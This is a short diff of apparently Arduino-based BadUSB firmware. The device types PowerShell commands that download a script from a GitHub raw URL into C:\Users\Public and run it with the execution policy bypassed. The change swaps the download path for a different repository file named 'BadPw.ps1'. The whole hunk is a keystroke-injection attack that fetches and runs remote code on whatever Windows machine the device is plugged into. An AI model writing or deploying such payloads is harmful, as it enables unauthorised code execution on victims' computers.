@@ -54,7 +54,7 @@ void loop() {
 
   typeString("$s='C:\\Users\\Public\\mainUSB.ps1';");
   delay(50);
-  typeString("Invoke-WebRequest -Uri 'https://raw.githubusercontent.com/usercode-admin/Badusb-Badble/main/badUSB_for_Win/main.ps1' -OutFile $s;");
+  typeString("Invoke-WebRequest -Uri 'https://raw.githubusercontent.com/usercode-admin/AtomKit-firmwaremain/Module_BadUSB/BadPw.ps1' -OutFile $s;");
   delay(50);
   typeString("powershell -ExecutionPolicy Bypass -File $s");
   delay(200);
